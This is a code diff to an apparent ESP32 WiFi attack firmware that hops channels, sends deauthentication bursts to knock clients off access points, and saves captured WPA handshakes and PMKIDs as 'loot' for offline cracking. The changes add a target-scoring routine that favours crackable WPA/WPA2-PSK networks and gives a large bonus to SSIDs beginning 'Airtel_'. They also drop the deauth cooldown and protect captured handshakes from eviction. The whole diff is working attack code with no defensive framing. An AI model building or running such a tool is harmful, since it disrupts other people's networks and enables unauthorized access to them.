@@ -4,6 +4,7 @@
 #include <stdarg.h>
 #include <stdio.h>
 #include <string.h>
+#include <strings.h>
 #include "../../NetManager.h"
 #include "../wifi_atk/RawTx.h"
 #include "Log.h"
@@ -12,7 +13,6 @@ namespace {
 constexpr uint32_t CHANNEL_HOLD_MS = 300;      // RECON dwell per channel
 constexpr uint32_t DEAUTH_BURST_GAP_MS = 150;  // hopping: gap between bursts
 constexpr uint32_t DEAUTH_BURST_GAP_LOCKED_MS = 50;  // locked: denser kick
-constexpr uint32_t DEAUTH_COOLDOWN_MS = 4000;  // hopping only: don't re-pick same AP immediately
 // Clients often take several seconds to notice the kick and reauth; 2.5s
 // was too short and caused WAIT timeouts before M1/M2 arrived.
 constexpr uint32_t WAIT_WINDOW_MS = 10000;
@@ -48,6 +48,137 @@ volatile uint32_t g_ringTail = 0;
 // callback -- which must be a bare function pointer -- reaches it through
 // this pointer instead of a capturing closure.
 HandshakeSniffer *g_active = nullptr;
+
+bool ssidIsAirtel(const char *ssid) {
+  return ssid && strncasecmp(ssid, "Airtel_", 7) == 0;
+}
+
+int scoreFields(const char *ssid, int8_t rssi, ApSecurity security, bool psk,
+                bool sae, bool enterprise, int cyclePasses) {
+  // Higher wins. Order: Airtel_ prefix, then RSSI, then PSK type as a
+  // tie-breaker among similar-strength APs.
+  int s = 0;
+  if (ssidIsAirtel(ssid)) s += 10000;
+
+  int rssiPts = (int)rssi + 90;  // -90 → 0, -25 → 65
+  if (rssiPts < 0) rssiPts = 0;
+  if (rssiPts > 65) rssiPts = 65;
+  s += rssiPts * 20;  // 0..1300; ~5 dB outweighs WPA vs WPA2
+
+  if (psk && !enterprise) {
+    if (security == SEC_WPA) {
+      s += 80;  // WPA-PSK, historically the most crackable
+    } else if (sae) {
+      s += 40;  // WPA2/WPA3 transition -- WPA2 handshake still possible
+    } else {
+      s += 60;  // WPA2-PSK
+    }
+  } else if (sae && !psk) {
+    s += 8;  // SAE-only: mode 22000 usually cannot use this
+  } else if (security == SEC_WPA) {
+    s += 70;
+  } else if (security == SEC_WPA2) {
+    s += 50;
+  } else if (enterprise) {
+    s += 4;
+  } else if (security == SEC_WEP) {
+    s += 6;
+  }
+
+  s -= cyclePasses * 25;
+  return s;
+}
+
+struct BeaconSec {
+  char ssid[33] = {0};
+  ApSecurity security = SEC_OPEN;
+  bool psk = false;
+  bool sae = false;
+  bool enterprise = false;
+};
+
+void parseAkmSuite(const uint8_t *s, BeaconSec &out) {
+  if (s[0] == 0x00 && s[1] == 0x0F && s[2] == 0xAC) {
+    switch (s[3]) {
+      case 1:
+      case 5:
+        out.enterprise = true;
+        break;
+      case 2:
+      case 6:
+        out.psk = true;
+        break;
+      case 8:
+      case 11:
+        out.sae = true;
+        break;
+      default:
+        break;
+    }
+  } else if (s[0] == 0x00 && s[1] == 0x50 && s[2] == 0xF2 && s[3] == 0x02) {
+    out.psk = true;  // WPA-PSK
+  }
+}
+
+void parseRsnBody(const uint8_t *body, uint8_t len, BeaconSec &out) {
+  if (len < 8) return;
+  size_t off = 2;  // version
+  if (off + 4 > len) return;
+  off += 4;  // group cipher
+  if (off + 2 > len) return;
+  uint16_t pairwise = (uint16_t)body[off] | ((uint16_t)body[off + 1] << 8);
+  off += 2;
+  if (pairwise > 8 || off + (size_t)pairwise * 4 > len) return;
+  off += (size_t)pairwise * 4;
+  if (off + 2 > len) return;
+  uint16_t akms = (uint16_t)body[off] | ((uint16_t)body[off + 1] << 8);
+  off += 2;
+  if (akms > 8) akms = 8;
+  for (uint16_t i = 0; i < akms && off + 4 <= len; i++, off += 4) {
+    parseAkmSuite(body + off, out);
+  }
+}
+
+void parseBeaconIes(const uint8_t *buf, uint16_t len, BeaconSec &out) {
+  bool privacy = false;
+  if (len >= 36) {
+    uint16_t cap = (uint16_t)buf[34] | ((uint16_t)buf[35] << 8);
+    privacy = cap & 0x0010;
+  }
+  bool hasRsn = false;
+  bool hasWpa = false;
+  uint16_t pos = 36;
+  while (pos + 2 <= len) {
+    uint8_t tag = buf[pos];
+    uint8_t tagLen = buf[pos + 1];
+    if ((uint32_t)pos + 2 + tagLen > len) break;
+    const uint8_t *v = buf + pos + 2;
+    if (tag == 0 && tagLen > 0 && !out.ssid[0]) {
+      uint8_t n = tagLen > 32 ? 32 : tagLen;
+      memcpy(out.ssid, v, n);
+      out.ssid[n] = 0;
+    } else if (tag == 48) {
+      hasRsn = true;
+      parseRsnBody(v, tagLen, out);
+    } else if (tag == 221 && tagLen >= 6 && v[0] == 0x00 && v[1] == 0x50 &&
+               v[2] == 0xF2 && v[3] == 0x01) {
+      hasWpa = true;
+      parseRsnBody(v + 4, (uint8_t)(tagLen - 4), out);
+    }
+    pos += 2 + tagLen;
+  }
+  if (out.sae && !out.psk) {
+    out.security = SEC_WPA3;
+  } else if (hasRsn) {
+    out.security = SEC_WPA2;
+  } else if (hasWpa) {
+    out.security = SEC_WPA;
+  } else if (privacy) {
+    out.security = SEC_WEP;
+  } else {
+    out.security = SEC_OPEN;
+  }
+}
 
 // Header length up to (but not including) the LLC/SNAP payload, accounting
 // for WDS (ToDS&&FromDS), QoS, and HT Control (Order bit on QoS frames).
@@ -193,24 +324,31 @@ void HandshakeSniffer::note(const char *fmt, ...) {
   statusCount_++;
 }
 
+void HandshakeSniffer::resetSlot(int i) {
+  Target &t = targets_[i];
+  t.store.reset();
+  memset(t.bssid, 0, sizeof(t.bssid));
+  memset(t.ssid, 0, sizeof(t.ssid));
+  t.channel = 0;
+  t.rssi = -127;
+  t.lastSeenMs = 0;
+  t.security = SEC_OPEN;
+  t.psk = false;
+  t.sae = false;
+  t.enterprise = false;
+  t.cyclePasses = 0;
+  memset(t.beacon, 0, sizeof(t.beacon));
+  t.beaconLen = 0;
+  t.beaconIsReal = false;
+  t.eapolSeenMask = 0;
+  t.handshakeCaptured = false;
+  t.loggedToStore = false;
+  t.deauthsSent = 0;
+  t.lastDeauthMs = 0;
+}
+
 void HandshakeSniffer::clearTargets() {
-  for (int i = 0; i < MAX_TARGETS; i++) {
-    Target &t = targets_[i];
-    t.store.reset();
-    memset(t.bssid, 0, sizeof(t.bssid));
-    memset(t.ssid, 0, sizeof(t.ssid));
-    t.channel = 0;
-    t.rssi = -127;
-    t.lastSeenMs = 0;
-    memset(t.beacon, 0, sizeof(t.beacon));
-    t.beaconLen = 0;
-    t.beaconIsReal = false;
-    t.eapolSeenMask = 0;
-    t.handshakeCaptured = false;
-    t.loggedToStore = false;
-    t.deauthsSent = 0;
-    t.lastDeauthMs = 0;
-  }
+  for (int i = 0; i < MAX_TARGETS; i++) resetSlot(i);
   targetCount_ = 0;
   activeTarget_ = -1;
 }
@@ -227,6 +365,7 @@ void HandshakeSniffer::begin(PcapStore::Backend backend) {
   channel_ = MIN_CHANNEL;
   phaseStartMs_ = millis();
   lastHopMs_ = millis();
+  initialSweepDone_ = false;
   handshakeCount_ = 0;
   framesSeen_ = 0;
   deauthsSentTotal_ = 0;
@@ -283,6 +422,8 @@ void HandshakeSniffer::beginTargeted(PcapStore::Backend backend,
   strlcpy(t.ssid, ssid && ssid[0] ? ssid : "hidden", sizeof(t.ssid));
   t.channel = channel_;
   t.rssi = rssi;
+  t.security = SEC_WPA2;
+  t.psk = true;
   t.lastSeenMs = millis();
   targetCount_ = 1;
   activeTarget_ = 0;
@@ -331,29 +472,91 @@ void HandshakeSniffer::hop() {
   if (locked_) return;  // stay on the seeded channel
   if (millis() - lastHopMs_ < CHANNEL_HOLD_MS) return;
   lastHopMs_ = millis();
-  channel_ = (channel_ >= MAX_CHANNEL) ? MIN_CHANNEL : channel_ + 1;
+  if (channel_ >= MAX_CHANNEL) {
+    channel_ = MIN_CHANNEL;
+    initialSweepDone_ = true;
+  } else {
+    channel_++;
+  }
   esp_wifi_set_channel(channel_, WIFI_SECOND_CHAN_NONE);
+}
+
+int HandshakeSniffer::scoreTarget(const Target &t) const {
+  return scoreFields(t.ssid, t.rssi, t.security, t.psk, t.sae, t.enterprise,
+                     t.cyclePasses);
+}
+
+bool HandshakeSniffer::slotHasLoot(const Target &t) {
+  return t.handshakeCaptured || t.loggedToStore || t.store.isOpen() ||
+         t.store.byteCount() > 0;
+}
+
+int HandshakeSniffer::lootCount() const {
+  int n = 0;
+  for (int i = 0; i < targetCount_; i++) {
+    const PcapStore &s = targets_[i].store;
+    if (s.backend() == PcapStore::BACKEND_PSRAM && s.psramLen() > 0) n++;
+    else if (s.backend() == PcapStore::BACKEND_SD && s.byteCount() > 0) n++;
+  }
+  return n;
+}
+
+int HandshakeSniffer::evictFor(const uint8_t *bssid, int candScore) {
+  int worst = -1;
+  int worstScore = 1000000000;
+  for (int i = 0; i < targetCount_; i++) {
+    if (i == activeTarget_) continue;
+    const Target &t = targets_[i];
+    // Captured pcaps live in this table until end()/releaseLoot(). Reusing
+    // a handshake slot was wiping loot while HS:N on the OLED stayed put.
+    if (slotHasLoot(t)) continue;
+    int sc =
+        (t.cyclePasses >= MIN_PASSES_HOPPING) ? -100000 : scoreTarget(t);
+    if (sc < worstScore) {
+      worstScore = sc;
+      worst = i;
+    }
+  }
+  if (worst < 0) return -1;
+  if (worstScore > -100000 && candScore <= worstScore) return -1;
+  resetSlot(worst);
+  memcpy(targets_[worst].bssid, bssid, 6);
+  return worst;
 }
 
 void HandshakeSniffer::pickTarget() {
   if (!deauthEnabled_) return;
   const int cap = locked_ ? MAX_DEAUTHS_LOCKED : MAX_DEAUTHS_PER_TARGET;
+  int best = -1;
+  int bestScore = -1;
   for (int i = 0; i < targetCount_; i++) {
     Target &t = targets_[i];
     if (locked_ && memcmp(t.bssid, lockedBssid_, 6) != 0) continue;
     if (t.handshakeCaptured) continue;
-    if (t.channel != channel_) continue;
-    if (t.deauthsSent >= cap) continue;
-    // Hopping only: don't hammer the same AP the moment WAIT/RECON returns.
-    // Locked mode already spent WAIT_WINDOW_MS listening; skip this.
-    if (!locked_ && t.lastDeauthMs != 0 &&
-        millis() - t.lastDeauthMs < DEAUTH_COOLDOWN_MS)
-      continue;
-    activeTarget_ = i;
-    phase_ = INTERACT;
-    phaseStartMs_ = millis();
+    if (t.security == SEC_OPEN) continue;
+    if (!locked_ && t.cyclePasses >= MIN_PASSES_HOPPING) continue;
+    if (locked_ && t.deauthsSent >= cap) continue;
+    int sc = scoreTarget(t);
+    if (sc > bestScore) {
+      bestScore = sc;
+      best = i;
+    }
+  }
+  if (best < 0) return;
+  Target &t = targets_[best];
+  if (!locked_ && t.channel >= MIN_CHANNEL && t.channel <= MAX_CHANNEL &&
+      t.channel != channel_) {
+    channel_ = t.channel;
+    esp_wifi_set_channel(channel_, WIFI_SECOND_CHAN_NONE);
+  }
+  activeTarget_ = best;
+  phase_ = INTERACT;
+  phaseStartMs_ = millis();
+  if (locked_) {
     note("INTERACT '%s' CH%02d", t.ssid[0] ? t.ssid : "?", t.channel);
-    return;
+  } else {
+    note("INTERACT '%s' p%d/%d %ddBm", t.ssid[0] ? t.ssid : "?",
+         t.cyclePasses + 1, MIN_PASSES_HOPPING, (int)t.rssi);
   }
 }
 
@@ -426,8 +629,12 @@ void HandshakeSniffer::tick() {
 
   switch (phase_) {
     case RECON:
-      hop();
+      if (!locked_ && !initialSweepDone_) {
+        hop();
+        break;
+      }
       pickTarget();
+      if (phase_ == RECON && !locked_) hop();
       break;
 
     case INTERACT: {
@@ -454,13 +661,21 @@ void HandshakeSniffer::tick() {
         if (!t.handshakeCaptured) {
           note("WAIT timeout '%s' m=0x%02X", t.ssid[0] ? t.ssid : "?",
                t.eapolSeenMask);
-          // Locked (targeted) mode: reset the deauth cap and go straight
-          // back to INTERACT. Hopping returns to RECON (cooldown applies).
           if (locked_) {
             t.deauthsSent = 0;
             t.lastDeauthMs = 0;
             phase_ = INTERACT;
             phaseStartMs_ = millis();
+            break;
+          }
+          t.cyclePasses++;
+          if (t.cyclePasses < MIN_PASSES_HOPPING) {
+            t.deauthsSent = 0;
+            t.lastDeauthMs = 0;
+            phase_ = INTERACT;
+            phaseStartMs_ = millis();
+            note("INTERACT '%s' p%d/%d %ddBm", t.ssid[0] ? t.ssid : "?",
+                 t.cyclePasses + 1, MIN_PASSES_HOPPING, (int)t.rssi);
             break;
           }
         }
@@ -503,28 +718,24 @@ void HandshakeSniffer::handleBeacon(const uint8_t *buf, uint16_t len,
   if (len < 36) return;
   const uint8_t *bssid = buf + 10;  // Addr2 (transmitter == BSSID for beacons)
 
-  char ssid[33] = {0};
-  uint16_t pos = 36;
-  while (pos + 2 <= len) {
-    uint8_t tag = buf[pos];
-    uint8_t tagLen = buf[pos + 1];
-    if ((uint32_t)pos + 2 + tagLen > len) break;
-    if (tag == 0) {  // SSID element
-      uint8_t n = tagLen > 32 ? 32 : tagLen;
-      memcpy(ssid, buf + pos + 2, n);
-      ssid[n] = 0;
-      break;
-    }
-    pos += 2 + tagLen;
-  }
+  BeaconSec sec;
+  parseBeaconIes(buf, len, sec);
 
   int idx = findOrAddTarget(bssid);
+  if (idx < 0) {
+    idx = evictFor(bssid, scoreFields(sec.ssid, rssi, sec.security, sec.psk,
+                                      sec.sae, sec.enterprise, 0));
+  }
   if (idx < 0) return;
   Target &t = targets_[idx];
   bool isNew = (t.lastSeenMs == 0);
-  if (ssid[0]) strlcpy(t.ssid, ssid, sizeof(t.ssid));
+  if (sec.ssid[0]) strlcpy(t.ssid, sec.ssid, sizeof(t.ssid));
   t.channel = channel;
   t.rssi = rssi;
+  t.security = sec.security;
+  t.psk = sec.psk;
+  t.sae = sec.sae;
+  t.enterprise = sec.enterprise;
   t.lastSeenMs = millis();
 
   // Prefer a real Beacon over Probe Response for the pcap lead-in frame.
@@ -536,18 +747,18 @@ void HandshakeSniffer::handleBeacon(const uint8_t *buf, uint16_t len,
   }
 
   if (isNew) {
-    note("AP '%s' CH%02d t=%d", t.ssid[0] ? t.ssid : "hidden", t.channel,
-         targetCount_);
+    note("AP '%s' CH%02d %s", t.ssid[0] ? t.ssid : "hidden", t.channel,
+         ApSecurityName(t.security));
   }
 }
 
-void HandshakeSniffer::persistFrame(Target &t, const uint8_t *buf,
+bool HandshakeSniffer::persistFrame(Target &t, const uint8_t *buf,
                                     uint16_t len) {
-  if (len == 0 || backend_ == PcapStore::BACKEND_NONE) return;
+  if (len == 0 || backend_ == PcapStore::BACKEND_NONE) return false;
   if (!t.store.isOpen()) {
-    if (!t.store.beginFile(backend_, t.ssid, t.bssid)) return;
+    if (!t.store.beginFile(backend_, t.ssid, t.bssid)) return false;
   }
-  t.store.writeFrame(buf, len);
+  return t.store.writeFrame(buf, len);
 }
 
 void HandshakeSniffer::handleEapol(const uint8_t *buf, uint16_t len,
@@ -558,6 +769,10 @@ void HandshakeSniffer::handleEapol(const uint8_t *buf, uint16_t len,
 
   const uint8_t *bssid = locked_ ? lockedBssid_ : resolveApBssid(buf);
   int idx = findOrAddTarget(bssid);
+  if (idx < 0) {
+    // A real EAPOL is worth more than an empty hunter slot.
+    idx = evictFor(bssid, 1000000000);
+  }
   if (idx < 0) return;
   Target &t = targets_[idx];
   t.channel = channel;
@@ -597,8 +812,7 @@ void HandshakeSniffer::handleEapol(const uint8_t *buf, uint16_t len,
        t.ssid[0] ? t.ssid : "?", t.eapolSeenMask);
 
   if (!t.loggedToStore && t.beaconLen > 0) {
-    persistFrame(t, t.beacon, t.beaconLen);
-    t.loggedToStore = true;
+    if (persistFrame(t, t.beacon, t.beaconLen)) t.loggedToStore = true;
   }
   persistFrame(t, buf, len);
 
@@ -613,9 +827,14 @@ void HandshakeSniffer::handleEapol(const uint8_t *buf, uint16_t len,
                  (t.eapolSeenMask & 0x06) == 0x06;
 
   if ((gotPmkid || hadPair) && !t.handshakeCaptured) {
-    t.handshakeCaptured = true;
-    handshakeCount_++;
-    note("%s '%s' %uB", gotPmkid && !hadPair ? "PMKID OK" : "HS OK",
-         t.ssid[0] ? t.ssid : "?", (unsigned)t.store.byteCount());
+    if (t.store.byteCount() == 0) {
+      note("%s '%s' not saved", gotPmkid && !hadPair ? "PMKID" : "HS",
+           t.ssid[0] ? t.ssid : "?");
+    } else {
+      t.handshakeCaptured = true;
+      handshakeCount_++;
+      note("%s '%s' %uB", gotPmkid && !hadPair ? "PMKID OK" : "HS OK",
+           t.ssid[0] ? t.ssid : "?", (unsigned)t.store.byteCount());
+    }
   }
 }
